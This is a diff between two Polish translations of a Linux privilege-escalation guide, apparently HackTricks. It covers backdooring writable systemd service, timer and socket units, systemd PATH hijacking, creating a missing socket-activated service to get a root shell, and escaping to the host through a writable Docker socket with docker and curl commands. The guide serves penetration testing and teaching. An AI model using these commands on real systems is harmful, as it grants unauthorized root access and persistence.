 
-### Pliki _.service_ z prawem zapisu
+### <span class="translation-source-anchor" id="writable-service-files"></span>Pliki _.service_ z prawem zapisu
 
-Sprawdź, czy możesz zapisywać dowolny plik `.service`. Jeśli tak, **możesz go zmodyfikować**, aby **uruchamiał** twoje **backdoor**, gdy usługa zostanie **uruchomiona**, **ponownie uruchomiona** lub **zatrzymana** (może być konieczne poczekać na ponowne uruchomienie maszyny).\
-Na przykład utwórz backdoor w pliku .service, dodając **`ExecStart=/tmp/script.sh`**
+Sprawdź, czy możesz zapisywać w którymkolwiek pliku `.service`. Jeśli tak, **możesz go zmodyfikować** , aby **uruchamiał** twój **backdoor, gdy usługa zostanie** **uruchomiona**, **ponownie uruchomiona** lub **zatrzymana** (być może trzeba będzie poczekać na ponowne uruchomienie maszyny).\
+Na przykład utwórz backdoor w pliku .service za pomocą **`ExecStart=/tmp/script.sh`**
 
-### Pliki binarne usług z prawem zapisu
+### <span class="translation-source-anchor" id="writable-service-binaries"></span>Pliki binarne usług z prawem zapisu
 
-Pamiętaj, że jeśli masz **uprawnienia do zapisu do plików binarnych uruchamianych przez usługi**, możesz zamienić je na backdoor, który zostanie uruchomiony przy ponownym uruchomieniu usług.
+Pamiętaj, że jeśli masz **uprawnienia do zapisu plików binarnych uruchamianych przez usługi**, możesz zastąpić je backdoorami, tak aby po ponownym uruchomieniu usług uruchamiane były backdoory.
 
-### PATH systemd - ścieżki względne
+### <span class="translation-source-anchor" id="systemd-path---relative-paths"></span>PATH systemd — ścieżki względne
 
-Możesz sprawdzić ścieżkę PATH używaną przez **systemd** za pomocą:
+Możesz sprawdzić PATH używany przez **systemd** za pomocą:
 
 ```bash
 systemctl show-environment
 ```
 
-Jeśli możesz **zapisywać** w którymkolwiek z folderów ścieżki, możesz być w stanie **eskalować uprawnienia**. Musisz poszukać **ścieżek względnych używanych w plikach konfiguracyjnych usług**, takich jak:
+Jeśli okaże się, że możesz **zapisywać** w którymkolwiek katalogu ze ścieżki, być może uda ci się **eskalować uprawnienia**. Poszukaj **ścieżek względnych używanych w plikach konfiguracji usług** , takich jak:
 
 ```bash
 ExecStart=faraday-server
@@ -700,23 +700,23 @@ ExecStart=/bin/sh -ec 'ifup --allow=hotplug %I; ifquery --state %I'
 ExecStop=/bin/sh "uptux-vuln-bin3 -stuff -hello"
 ```
 
-Następnie utwórz **plik wykonywalny** o **takiej samej nazwie jak binarny plik ze ścieżki względnej** w zapisywalnym przez Ciebie katalogu systemd PATH. Gdy usługa otrzyma polecenie wykonania podatnej akcji (**Start**, **Stop**, **Reload**), uruchomiony zostanie Twój **backdoor** (nieuprzywilejowani użytkownicy zwykle nie mogą uruchamiać ani zatrzymywać usług, ale sprawdź, czy możesz użyć `sudo -l`).
+Następnie utwórz **plik wykonywalny** o **takiej samej nazwie jak plik binarny wskazany ścieżką względną** w zapisywalnym przez ciebie katalogu ze ścieżki systemd. Gdy usługa zostanie poproszona o wykonanie podatnej akcji (**uruchomienie**, **zatrzymanie**, **ponowne załadowanie**), zostanie uruchomiony twój **backdoor** (użytkownicy bez uprawnień zwykle nie mogą uruchamiać ani zatrzymywać usług, ale sprawdź, czy możesz użyć `sudo -l`).
 
 **Więcej informacji o usługach znajdziesz w `man systemd.service`.**
 
-## **Timery**
+## <span class="translation-source-anchor" id="timers"></span>**Timery**
 
-**Timery** to pliki jednostek systemd, których nazwa kończy się na `**.timer**` i które kontrolują pliki `**.service**` lub zdarzenia. **Timery** mogą być używane jako alternatywa dla crona, ponieważ mają wbudowaną obsługę zdarzeń kalendarzowych i monotonicznych oraz mogą działać asynchronicznie.
+**Timery** to pliki jednostek systemd, których nazwy kończą się na `**.timer**` i które sterują plikami `**.service**` lub zdarzeniami. **Timery** mogą służyć jako alternatywa dla crona, ponieważ obsługują zdarzenia kalendarzowe i zdarzenia monotoniczne oraz mogą działać asynchronicznie.
 
-Możesz wyliczyć wszystkie timery za pomocą:
+Możesz wyświetlić listę wszystkich timerów za pomocą:
 
 ```bash
 systemctl list-timers --all
 ```
 
-### Zapisywalne timery
+### <span class="translation-source-anchor" id="writable-timers"></span>Timery z możliwością zapisu
 
-Jeśli możesz zmodyfikować timer, możesz sprawić, że będzie uruchamiał istniejące jednostki systemd (takie jak `.service` lub `.target`).
+Jeśli możesz modyfikować timer, możesz sprawić, że będzie wykonywał niektóre jednostki systemd.unit (takie jak `.service` lub `.target`)
 
 ```bash
 Unit=backdoor.service
@@ -724,16 +724,16 @@ Unit=backdoor.service
 
 W dokumentacji można przeczytać, czym jest Unit:
 
-> Jednostka aktywowana po upływie czasu określonego przez timer. Argumentem jest nazwa jednostki bez sufiksu „.timer”. Jeśli nie została podana, domyślnie aktywowana jest usługa o tej samej nazwie co jednostka timera, z pominięciem sufiksu. (Zob. powyżej). Zaleca się, aby nazwa aktywowanej jednostki i nazwa jednostki timera były identyczne, z wyjątkiem sufiksu.
+> Jednostka, która ma zostać aktywowana po upłynięciu czasu timera. Argumentem jest nazwa jednostki, której rozszerzenie nie brzmi „.timer”. Jeśli nie podano tej wartości, domyślnie jest to usługa o tej samej nazwie co jednostka timera, z pominięciem rozszerzenia. (Patrz wyżej). Zaleca się, aby nazwa aktywowanej jednostki i nazwa jednostki timera były identyczne, z wyjątkiem rozszerzenia.
 
-Aby wykorzystać to uprawnienie, musisz:
+Aby wykorzystać to uprawnienie, należy zatem:
 
 - Znaleźć jednostkę systemd (np. `.service`), która **wykonuje zapisywalny plik binarny**
-- Znaleźć jednostkę systemd, która **wykonuje ścieżkę względną**, i mieć **uprawnienia do zapisu do zmiennej PATH systemd** (aby podszyć się pod ten plik wykonywalny)
+- Znaleźć jednostkę systemd, która **wykonuje ścieżkę względną** , oraz mieć **uprawnienia do zapisu** w **ścieżce PATH systemd** (aby podszyć się pod ten plik wykonywalny)
 
-**Więcej informacji o timerach znajdziesz w `man systemd.timer`.**
+**Dowiedz się więcej o timerach, wpisując `man systemd.timer`.**
 
-### **Włączanie timera**
+### <span class="translation-source-anchor" id="enabling-timer"></span>**Włączanie timera**
 
 Aby włączyć timer, potrzebujesz uprawnień roota i musisz wykonać:
 
@@ -742,34 +742,34 @@ sudo systemctl enable backu2.timer
 Created symlink /etc/systemd/system/multi-user.target.wants/backu2.timer → /lib/systemd/system/backu2.timer.
 ```
 
-Zwróć uwagę, że **timer** jest **aktywowany** przez utworzenie dowiązania symbolicznego do niego w `/etc/systemd/system/<WantedBy_section>.wants/<name>.timer`
+Zwróć uwagę, że **timer** jest **aktywowany** przez utworzenie do niego dowiązania symbolicznego w `/etc/systemd/system/<WantedBy_section>.wants/<name>.timer`
 
-## Gniazda
+## <span class="translation-source-anchor" id="sockets"></span>Gniazda
 
-Unix Domain Sockets (UDS) umożliwiają **komunikację między procesami** na tej samej lub różnych maszynach w modelach klient-serwer. Do komunikacji między komputerami wykorzystują standardowe pliki deskryptorów Uniksa i są konfigurowane za pomocą plików `.socket`.<sup>[[14]](#references)</sup>
+Gniazda domeny Unix (UDS) umożliwiają **komunikację między procesami** na tej samej lub różnych maszynach w modelach klient-serwer. Do komunikacji między komputerami wykorzystują standardowe pliki deskryptorów Unix i są konfigurowane za pomocą plików `.socket`.<sup>[[14]](#references)</sup>
 
 Gniazda można konfigurować za pomocą plików `.socket`.
 
-**Więcej informacji o gniazdach znajdziesz w `man systemd.socket`.** W tym pliku można skonfigurować kilka interesujących parametrów:
+**Dowiedz się więcej o gniazdach, wpisując `man systemd.socket`.** W tym pliku można skonfigurować kilka interesujących parametrów:
 
-- `ListenStream`, `ListenDatagram`, `ListenSequentialPacket`, `ListenFIFO`, `ListenSpecial`, `ListenNetlink`, `ListenMessageQueue`, `ListenUSBFunction`: Te opcje różnią się od siebie, ale podsumowując, służą do **wskazania, gdzie będzie nasłuchiwać** gniazdo (ścieżka do pliku gniazda AF_UNIX, adres IPv4/6 i/lub numer portu, na którym ma nasłuchiwać itd.).
-- `Accept`: Przyjmuje argument logiczny. Jeśli jego wartość to **true**, dla każdego przychodzącego połączenia **uruchamiana jest instancja usługi**, której przekazywane jest wyłącznie gniazdo połączenia. Jeśli jego wartość to **false**, wszystkie gniazda nasłuchujące są **przekazywane do uruchamianej jednostki usługi**, a dla wszystkich połączeń uruchamiana jest tylko jedna jednostka usługi. Ta wartość jest ignorowana w przypadku gniazd datagramowych i FIFO, gdzie jedna jednostka usługi bezwarunkowo obsługuje cały przychodzący ruch. **Domyślnie jest to false**. Ze względu na wydajność zaleca się pisanie nowych daemonów wyłącznie w sposób odpowiedni dla `Accept=no`.
-- `ExecStartPre`, `ExecStartPost`: Przyjmują jeden lub więcej wierszy poleceń, które są **wykonywane odpowiednio przed** lub **po utworzeniu** i powiązaniu gniazd/FIFO nasłuchujących. Pierwszym elementem wiersza polecenia musi być bezwzględna nazwa pliku, po której następują argumenty procesu.
-- `ExecStopPre`, `ExecStopPost`: Dodatkowe **polecenia**, które są **wykonywane odpowiednio przed** lub **po zamknięciu** i usunięciu gniazd/FIFO nasłuchujących.
-- `Service`: Określa nazwę jednostki **usługi, którą należy aktywować** po **nadejściu ruchu**. To ustawienie jest dozwolone tylko dla gniazd z `Accept=no`. Domyślnie jest to usługa o tej samej nazwie co gniazdo (z podmienionym rozszerzeniem). W większości przypadków użycie tej opcji nie powinno być konieczne.
+- `ListenStream`, `ListenDatagram`, `ListenSequentialPacket`, `ListenFIFO`, `ListenSpecial`, `ListenNetlink`, `ListenMessageQueue`, `ListenUSBFunction`: Te opcje się różnią, ale ich wspólnym celem jest **wskazanie, gdzie gniazdo będzie nasłuchiwać** (ścieżka do pliku gniazda AF_UNIX, adres IPv4/6 i/lub numer portu, na którym ma nasłuchiwać itd.)
+- `Accept`: Przyjmuje wartość logiczną. Jeśli **true**, dla każdego połączenia przychodzącego **uruchamiana jest instancja usługi** , której przekazywane jest wyłącznie gniazdo połączenia. Jeśli **false**, wszystkie gniazda nasłuchujące są **przekazywane uruchomionej jednostce usługi**, a dla wszystkich połączeń uruchamiana jest tylko jedna jednostka usługi. Ta wartość jest ignorowana w przypadku gniazd datagramowych i potoków FIFO, które zawsze obsługuje pojedyncza jednostka usługi. **Domyślnie false**. Ze względu na wydajność zaleca się pisać nowe demony wyłącznie w sposób zgodny z `Accept=no`.
+- `ExecStartPre`, `ExecStartPost`: Przyjmują jeden lub więcej wierszy poleceń, które są **wykonywane przed** lub **po** **utworzeniu** i powiązaniu nasłuchujących **gniazd** /potoków FIFO. Pierwszym elementem wiersza poleceń musi być bezwzględna nazwa pliku, po której następują argumenty procesu.
+- `ExecStopPre`, `ExecStopPost`: Dodatkowe **polecenia** , które są **wykonywane przed** lub **po** zamknięciu nasłuchujących **gniazd**/FIFO, które są odpowiednio **zamykane** i usuwane.
+- `Service`: Określa nazwę jednostki **usługi** , którą należy **aktywować** po **nadejściu ruchu**. To ustawienie jest dozwolone tylko dla gniazd z opcją Accept=no. Domyślnie jest to usługa o tej samej nazwie co gniazdo (z podmienionym sufiksem). W większości przypadków użycie tej opcji nie powinno być konieczne.
 
-### Zapisywalne pliki .socket
+### <span class="translation-source-anchor" id="writable-socket-files"></span>Zapisywalne pliki .socket
 
-Jeśli znajdziesz **zapisywalny** plik `.socket`, możesz **dodać** na początku sekcji `[Socket]` coś takiego: `ExecStartPre=/home/kali/sys/backdoor`, a backdoor zostanie uruchomiony przed utworzeniem gniazda. Dlatego **prawdopodobnie trzeba będzie poczekać na ponowne uruchomienie maszyny.**\
+Jeśli znajdziesz **zapisywalny** plik `.socket`, możesz **dodać** na początku sekcji `[Socket]` coś takiego: `ExecStartPre=/home/kali/sys/backdoor`, a backdoor zostanie uruchomiony przed utworzeniem gniazda. Dlatego **prawdopodobnie trzeba będzie poczekać na ponowne uruchomienie komputera.**\
 _Pamiętaj, że system musi korzystać z konfiguracji tego pliku gniazda, w przeciwnym razie backdoor nie zostanie uruchomiony_
 
-### Aktywacja gniazda + zapisywalna ścieżka jednostek (utworzenie brakującej usługi)
+### <span class="translation-source-anchor" id="socket-activation--writable-unit-path-create-missing-service"></span>Aktywacja gniazda + zapisywalna ścieżka jednostki (utworzenie brakującej usługi)
 
-Inną poważną błędną konfiguracją jest:
+Inną błędną konfiguracją o dużym wpływie jest:
 
 - jednostka gniazda z `Accept=no` i `Service=<name>.service`
 - brak wskazanej jednostki usługi
-- możliwość zapisu przez atakującego do `/etc/systemd/system` (lub innej ścieżki wyszukiwania jednostek)
+- atakujący może zapisywać w `/etc/systemd/system` (lub innej ścieżce wyszukiwania jednostek)
 
 W takim przypadku atakujący może utworzyć `<name>.service`, a następnie wywołać ruch do gniazda, aby systemd załadował nową usługę i uruchomił ją jako root.
 
@@ -792,17 +792,17 @@ nc -q0 127.0.0.1 9999
 /var/tmp/rootbash -p
 ```
 
-### Gniazda z prawem zapisu
+### <span class="translation-source-anchor" id="writable-sockets"></span>Zapisywalne gniazda
 
-Jeśli **zidentyfikujesz dowolne gniazdo z prawem zapisu** (_mówimy teraz o Unix Sockets, a nie o plikach konfiguracyjnych `.socket`_), **możesz komunikować się** z tym gniazdem i być może wykorzystać lukę.
+Jeśli **znajdziesz zapisywalne gniazdo** (_mówimy teraz o gniazdach Unix, a nie o plikach konfiguracyjnych `.socket`_), możesz **komunikować się** z tym gniazdem i być może wykorzystać lukę w zabezpieczeniach.
 
-### Enumeracja Unix Sockets
+### <span class="translation-source-anchor" id="enumerate-unix-sockets"></span>Wyliczanie gniazd Unix
 
 ```bash
 netstat -a -p --unix
 ```
 
-### Połączenie surowe
+### <span class="translation-source-anchor" id="raw-connection"></span>Połączenie surowe
 
 ```bash
 #apt-get install netcat-openbsd
@@ -813,54 +813,54 @@ nc -uU /tmp/socket #Connect to UNIX-domain datagram socket
 socat - UNIX-CLIENT:/dev/socket #connect to UNIX-domain socket, irrespective of its type
 ```
 
-**Przykład wykorzystania podatności:**
+**Przykład wykorzystania:**
 
 
 {{#ref}}
 ../../network-information/socket-command-injection.md
 {{#endref}}
 
-### Gniazda HTTP
+### <span class="translation-source-anchor" id="http-sockets"></span>Gniazda HTTP
 
-Pamiętaj, że mogą istnieć **gniazda nasłuchujące na żądania HTTP** (_nie chodzi mi o pliki .socket, ale o pliki działające jako gniazda Unix_). Możesz to sprawdzić za pomocą:
+Pamiętaj, że mogą istnieć **gniazda nasłuchujące żądań HTTP** (_nie chodzi mi o pliki .socket, lecz o pliki pełniące funkcję gniazd Unix_). Możesz to sprawdzić za pomocą:
 
 ```bash
 curl --max-time 2 --unix-socket /path/to/socket/file http://localhost/
 ```
 
-Jeśli socket **odpowiada na żądanie HTTP**, możesz się z nim **komunikować** i być może **wykorzystać jakąś podatność**.
+Jeśli gniazdo **odpowiada na żądanie HTTP** , możesz się z nim **komunikować** i być może **wykorzystać jakąś lukę w zabezpieczeniach**.
 
-### Zapisywalny socket Docker
+### <span class="translation-source-anchor" id="writable-docker-socket"></span>Zapisywalne gniazdo Dockera
 
-Socket Docker, często znajdujący się pod ścieżką `/var/run/docker.sock`, to krytyczny plik, który należy zabezpieczyć. Domyślnie jest zapisywalny przez użytkownika `root` i członków grupy `docker`. Dostęp do zapisu do tego socketu może prowadzić do eskalacji uprawnień. Oto opis, jak można to zrobić, oraz alternatywne metody na wypadek, gdyby Docker CLI nie było dostępne.
+Gniazdo Dockera, często znajdujące się w `/var/run/docker.sock`, jest krytycznym plikiem, który należy odpowiednio zabezpieczyć. Domyślnie zapis jest dozwolony dla użytkownika `root` i członków grupy `docker`. Dostęp do zapisu do tego gniazda może prowadzić do eskalacji uprawnień. Oto omówienie, jak można to zrobić, oraz alternatywne metody na wypadek, gdy interfejs Docker CLI jest niedostępny.
 
-#### **Eskalacja uprawnień za pomocą Docker CLI**
+#### <span class="translation-source-anchor" id="privilege-escalation-with-docker-cli"></span>**Eskalacja uprawnień za pomocą Docker CLI**
 
-Jeśli masz dostęp do zapisu do socketu Docker, możesz eskalować uprawnienia za pomocą następujących poleceń:<sup>[[15]](#references)</sup>
+Jeśli masz dostęp do zapisu do gniazda Docker, możesz eskalować uprawnienia za pomocą następujących poleceń:<sup>[[15]](#references)</sup>
 
 ```bash
 docker -H unix:///var/run/docker.sock run -v /:/host -it ubuntu chroot /host /bin/bash
 docker -H unix:///var/run/docker.sock run -it --privileged --pid=host debian nsenter -t 1 -m -u -n -i sh
 ```
 
-Te polecenia umożliwiają uruchomienie kontenera z dostępem na poziomie root do systemu plików hosta.
+Te polecenia pozwalają uruchomić kontener z dostępem na poziomie roota do systemu plików hosta.
 
-#### **Bezpośrednie użycie Docker API**
+#### <span class="translation-source-anchor" id="using-docker-api-directly"></span>**Bezpośrednie użycie API Dockera**
 
-Jeśli Docker CLI jest niedostępny, nadal można nadużyć socketu Docker, używając surowego HTTP przez socket Unix. Najbardziej niezawodny sposób:
+Jeśli interfejs Docker CLI jest niedostępny, gniazdo Dockera nadal można wykorzystać za pomocą surowych żądań HTTP przez gniazdo Unix. Najbardziej niezawodny sposób postępowania to:
 
-- utwórz długotrwały kontener pomocniczy z podmontowanym katalogiem root hosta
-- uruchom go
-- utwórz instancję `exec` wewnątrz tego kontenera pomocniczego
-- uruchom instancję `exec` i odczytaj wyniki za pośrednictwem API
+- utworzenie długotrwałego kontenera pomocniczego z podmontowanym katalogiem głównym hosta
+- uruchomienie go
+- utworzenie instancji `exec` wewnątrz tego kontenera pomocniczego
+- uruchomienie instancji `exec` i odczytanie danych wyjściowych za pośrednictwem API
 
-**Wyświetlanie obrazów Docker**
+**Wyświetlenie listy obrazów Dockera**
 
 ```bash
 curl --unix-socket /var/run/docker.sock http://localhost/images/json
 ```
 
-**Utwórz i uruchom kontener pomocniczy**
+**Utworzenie i uruchomienie kontenera pomocniczego**
 
 ```bash
 HELPER=helper
@@ -874,7 +874,7 @@ curl --unix-socket /var/run/docker.sock \
   -X POST "http://localhost/v1.47/containers/${HELPER}/start"
 ```
 
-**Utwórz instancję exec**
+**Utworzenie instancji exec**
 
 ```bash
 EXEC_ID=$(
@@ -887,7 +887,7 @@ EXEC_ID=$(
 )
 ```
 
-**Uruchom instancję exec i odczytaj wynik**
+**Uruchomienie instancji exec i odczytanie danych wyjściowych**
 
 ```bash
 curl --unix-socket /var/run/docker.sock \
@@ -896,31 +896,31 @@ curl --unix-socket /var/run/docker.sock \
   "http://localhost/v1.47/exec/${EXEC_ID}/start"
 ```
 
-Ten wzorzec jest zwykle bardziej niezawodny niż próby ręcznego sterowania `attach` za pomocą `socat` lub `nc -U`. Gdy możesz utworzyć pomocniczy kontener z `/:/host`, możesz użyć dodatkowych instancji `exec`, aby odczytywać pliki, takie jak `/host/root/...`, dodawać klucze SSH w `/host/root/.ssh` lub modyfikować pliki startowe hosta.
+Ten sposób jest zazwyczaj bardziej niezawodny niż próby ręcznego sterowania `attach` za pomocą `socat` lub `nc -U`. Gdy możesz utworzyć kontener pomocniczy z `/:/host`, możesz użyć dodatkowych instancji `exec`, aby odczytać pliki, takie jak `/host/root/...`, dodać klucze SSH w `/host/root/.ssh` lub zmodyfikować pliki startowe hosta.
 
-### Inne
+### <span class="translation-source-anchor" id="others"></span>Inne
 
-Pamiętaj, że jeśli masz uprawnienia do zapisu w gnieździe dockera, ponieważ **należysz do grupy `docker`**, masz [**więcej sposobów na eskalację uprawnień**](../../user-information/interesting-groups-linux-pe/index.html#docker-group). Jeśli [**API dockera nasłuchuje na porcie**, możesz również je skompromitować](../../../network-services-pentesting/2375-pentesting-docker.md#compromising).
+Pamiętaj, że jeśli masz uprawnienia do zapisu do gniazda Dockera, ponieważ jesteś **członkiem grupy `docker`** , masz [**więcej sposobów eskalacji uprawnień**](../../user-information/interesting-groups-linux-pe/index.html#docker-group). Jeśli [**API Dockera nasłuchuje na porcie** , możesz również je przejąć](../../../network-services-pentesting/2375-pentesting-docker.md#compromising).
 
-Sprawdź **więcej sposobów na ucieczkę z kontenerów lub nadużywanie środowisk uruchomieniowych kontenerów w celu eskalacji uprawnień**:
+Sprawdź **więcej sposobów na ucieczkę z kontenerów lub nadużywanie środowisk uruchomieniowych kontenerów w celu eskalacji uprawnień** :
 
 
 {{#ref}}
 ../../containers-namespaces/container-security/
 {{#endref}}
 
-## Eskalacja uprawnień za pomocą Containerd (ctr)
+## <span class="translation-source-anchor" id="containerd-ctr-privilege-escalation"></span>Eskalacja uprawnień w Containerd (ctr)
 
-Jeśli okaże się, że możesz używać polecenia **`ctr`**, przeczytaj następną stronę, ponieważ **możesz być w stanie go nadużyć w celu eskalacji uprawnień**:
+Jeśli okaże się, że możesz użyć polecenia **`ctr`** , przeczytaj następną stronę, ponieważ **możesz wykorzystać je do eskalacji uprawnień**:
 
 
 {{#ref}}
 ../../containers-namespaces/containerd-ctr-privilege-escalation.md
 {{#endref}}
 
-## Eskalacja uprawnień za pomocą **RunC**
+## <span class="translation-source-anchor" id="runc-privilege-escalation"></span>Eskalacja uprawnień w **RunC**
 
-Jeśli okaże się, że możesz używać polecenia **`runc`**, przeczytaj następną stronę, ponieważ **możesz być w stanie go nadużyć w celu eskalacji uprawnień**:
+Jeśli okaże się, że możesz użyć polecenia **`runc`** , przeczytaj poniższą stronę, ponieważ **możesz wykorzystać tę możliwość do eskalacji uprawnień**:
 
 
 {{#ref}}
@@ -929,15 +929,15 @@ Jeśli okaże się, że możesz używać polecenia **`runc`**, przeczytaj nastę
 
 ## **D-Bus**
 
-D-Bus to zaawansowany **system komunikacji międzyprocesowej (IPC)**, który umożliwia aplikacjom sprawną komunikację i współdzielenie danych. Zaprojektowany z myślą o nowoczesnych systemach Linux, zapewnia solidną strukturę obsługującą różne formy komunikacji między aplikacjami.<sup>[[16]](#references)</sup>
+D-Bus to zaawansowany **system komunikacji międzyprocesowej (IPC)** , który umożliwia aplikacjom wydajną komunikację i wymianę danych. Zaprojektowany z myślą o nowoczesnych systemach Linux, oferuje solidne środowisko do różnych form komunikacji między aplikacjami.<sup>[[16]](#references)</sup>
 
-System jest wszechstronny i obsługuje podstawowe IPC, usprawniające wymianę danych między procesami, podobnie jak **rozszerzone gniazda domeny UNIX**. Umożliwia także rozgłaszanie zdarzeń lub sygnałów, ułatwiając płynną integrację komponentów systemu. Na przykład sygnał od demona Bluetooth informujący o przychodzącym połączeniu może spowodować wyciszenie odtwarzacza muzyki, poprawiając komfort użytkowania. D-Bus obsługuje również system obiektów zdalnych, upraszczający żądania usług i wywoływanie metod między aplikacjami, a tym samym usprawniający procesy, które tradycyjnie były złożone.
+System jest wszechstronny i obsługuje podstawową komunikację IPC, która usprawnia wymianę danych między procesami, przypominając **rozszerzone gniazda domeny UNIX**. Ponadto ułatwia rozgłaszanie zdarzeń lub sygnałów, zapewniając płynną integrację komponentów systemu. Na przykład sygnał demona Bluetooth o połączeniu przychodzącym może spowodować wyciszenie odtwarzacza muzyki, poprawiając komfort użytkownika. Dodatkowo D-Bus obsługuje system obiektów zdalnych, upraszczając żądania usług i wywołania metod między aplikacjami oraz usprawniając procesy, które tradycyjnie były złożone.
 
-D-Bus działa w oparciu o **model zezwalania/odmawiania**, zarządzając uprawnieniami do wiadomości (wywołań metod, emisji sygnałów itp.) na podstawie łącznego efektu pasujących reguł zasad. Zasady te określają interakcje z magistralą i mogą umożliwić eskalację uprawnień poprzez wykorzystanie tych uprawnień.
+D-Bus działa w oparciu o **model zezwalania i odmawiania**, zarządzając uprawnieniami do wysyłania wiadomości (wywołań metod, emisji sygnałów itp.) na podstawie łącznego działania pasujących reguł zasad. Zasady te określają interakcje z magistralą i mogą umożliwiać eskalację uprawnień przez wykorzystanie tych uprawnień.
 
-Poniżej przedstawiono przykład takiej zasady z pliku `/etc/dbus-1/system.d/wpa_supplicant.conf`, określającej uprawnienia użytkownika root do posiadania nazwy, wysyłania wiadomości do i odbierania wiadomości od `fi.w1.wpa_supplicant1`.
+Przykład takiej zasady w pliku `/etc/dbus-1/system.d/wpa_supplicant.conf` przedstawia uprawnienia użytkownika root do bycia właścicielem, wysyłania wiadomości do oraz odbierania wiadomości od `fi.w1.wpa_supplicant1`.
 
-Zasady bez określonego użytkownika lub grupy mają zastosowanie globalne, a zasady kontekstu „default” dotyczą wszystkich przypadków nieobjętych innymi, bardziej szczegółowymi zasadami.
+Zasady bez określonego użytkownika lub grupy mają zastosowanie do wszystkich, a zasady kontekstu „default” dotyczą wszystkich przypadków, których nie obejmują inne, bardziej szczegółowe zasady.
 
 ```xml
 <policy user="root">
@@ -948,18 +948,18 @@ Zasady bez określonego użytkownika lub grupy mają zastosowanie globalne, a za
 </policy>
 ```
 
-**Dowiedz się tutaj, jak enumerować i exploitować komunikację D-Bus:**
+**Dowiedz się tutaj, jak wyliczać zasoby komunikacji D-Bus i wykorzystywać je:**
 
 
 {{#ref}}
 ../../processes-crontab-systemd-dbus/d-bus-enumeration-and-command-injection-privilege-escalation.md
 {{#endref}}
 
-## **Sieć**
+## <span class="translation-source-anchor" id="network"></span>**Sieć**
 
-Zawsze warto przeprowadzić enumerację sieci i ustalić pozycję maszyny.
+Zawsze warto zbadać sieć i ustalić pozycję maszyny.
 
-### Ogólna enumeracja
+### <span class="translation-source-anchor" id="generic-enumeration"></span>Ogólne rozpoznanie
 
 ```bash
 #Hostname, hosts and DNS
@@ -1018,11 +1018,11 @@ sudo conntrack -L 2>/dev/null | head -n 20
 lsof -i
 ```
 
-Jeśli aktywny wpis `/etc/inetd.conf` uruchamia GNU Inetutils `telnetd` jako root, sprawdź skonfigurowaną wersję binarną i lokalny listener, nawet jeśli port jest zbindowany tylko do loopback. GNU Inetutils w wersjach od 1.9.3 do 2.7 zawierało [bypass uwierzytelniania Telnet](https://seclists.org/oss-sec/2026/q1/89), w którym dostarczona przez klienta wartość `USER` trafiała do `login -f` (CVE-2026-24061). Proces lub ciąg wersji to wskaźnik — przed uznaniem usługi za podatną potwierdź status poprawek od dostawcy i sprawdź rzeczywisty daemon. Więcej informacji zawiera [przewodnik po Telnet](../../../network-services-pentesting/pentesting-telnet.md).
+Jeśli aktywny wpis `/etc/inetd.conf` uruchamia jako root usługę `telnetd` z pakietu GNU Inetutils, sprawdź skonfigurowaną wersję pliku binarnego oraz lokalny port nasłuchujący, nawet jeśli jest on przypisany wyłącznie do interfejsu loopback. W wersjach GNU Inetutils od 1.9.3 do 2.7 występowało [obejście uwierzytelniania Telnet](https://seclists.org/oss-sec/2026/q1/89), w którym podana przez klienta wartość `USER` trafiała do `login -f` (CVE-2026-24061). Proces lub ciąg wersji jest jedynie wskazówką; przed uznaniem usługi za podatną sprawdź status poprawek dostawcy i działający demon. Więcej informacji zawiera [przewodnik po Telnecie](../../../network-services-pentesting/pentesting-telnet.md).
 
-### Szybka wstępna diagnostyka filtrowania ruchu wychodzącego
+### <span class="translation-source-anchor" id="outbound-filtering-quick-triage"></span>Szybka wstępna diagnostyka filtrowania ruchu wychodzącego
 
-Jeśli host może uruchamiać polecenia, ale callbacki zawodzą, szybko rozdziel filtrowanie DNS, transportu, proxy i tras:
+Jeśli host może wykonywać polecenia, ale połączenia zwrotne nie działają, szybko sprawdź filtrowanie DNS, transportu, serwera proxy i tras:
 
 ```bash
 # DNS over UDP and TCP (TCP fallback often survives UDP/53 filters)
@@ -1040,9 +1040,9 @@ env | grep -iE '^(http|https|ftp|all)_proxy|no_proxy'
 curl --socks5-hostname <ip>:1080 https://ifconfig.me
 ```
 
-### Otwarte porty
+### <span class="translation-source-anchor" id="open-ports"></span>Otwarte porty
 
-Zawsze sprawdzaj usługi sieciowe działające na maszynie, z którymi nie udało Ci się wcześniej nawiązać interakcji.
+Zawsze sprawdzaj usługi sieciowe działające na maszynie, z którymi nie można było wejść w interakcję przed uzyskaniem do niej dostępu:
 
 ```bash
 (netstat -punta || ss --ntpu)
@@ -1052,15 +1052,15 @@ ss -tulpn
 ss -tulpn | awk '{print $5}' | sort -u
 ```
 
-Klasyfikuj nasłuchujące usługi według adresu wiązania:
+Klasyfikuj porty nasłuchujące według adresu powiązania:
 
 - `0.0.0.0` / `[::]`: dostępne na wszystkich lokalnych interfejsach.
-- `127.0.0.1` / `::1`: dostępne tylko lokalnie (dobrzy kandydaci do tunnel/forward).
-- Konkretne wewnętrzne adresy IP (np. `10.x`, `172.16/12`, `192.168.x`, `fe80::`): zwykle dostępne tylko z segmentów wewnętrznych.
+- `127.0.0.1` / `::1`: tylko lokalne (dobrzy kandydaci do tunelowania/przekierowania).
+- Określone wewnętrzne adresy IP (np. `10.x`, `172.16/12`, `192.168.x`, `fe80::`): zwykle dostępne tylko z sieci wewnętrznych.
 
-### Procedura analizy usług dostępnych tylko lokalnie
+### <span class="translation-source-anchor" id="local-only-service-triage-workflow"></span>Procedura analizy usług dostępnych tylko lokalnie
 
-Po przejęciu hosta usługi powiązane z `127.0.0.1` często po raz pierwszy stają się dostępne z Twojego shella. Szybka procedura lokalna wygląda następująco:
+Po przejęciu hosta usługi nasłuchujące na `127.0.0.1` często po raz pierwszy stają się dostępne z poziomu powłoki. Szybka lokalna procedura wygląda następująco:
 
 ```bash
 # 1) Find local listeners
@@ -1077,9 +1077,9 @@ nc 127.0.0.1 <port>
 printf 'HELP\r\n' | nc 127.0.0.1 <port>
 ```
 
-### LinPEAS jako skaner sieciowy (tryb tylko-sieciowy)
+### <span class="translation-source-anchor" id="linpeas-as-a-network-scanner-network-only-mode"></span>LinPEAS jako skaner sieciowy (tryb tylko do skanowania sieci)
 
-Oprócz lokalnych kontroli PE linPEAS może działać jako ukierunkowany skaner sieciowy. Korzysta z dostępnych plików binarnych w `$PATH` (zwykle `fping`, `ping`, `nc`, `ncat`) i nie instaluje żadnych narzędzi.
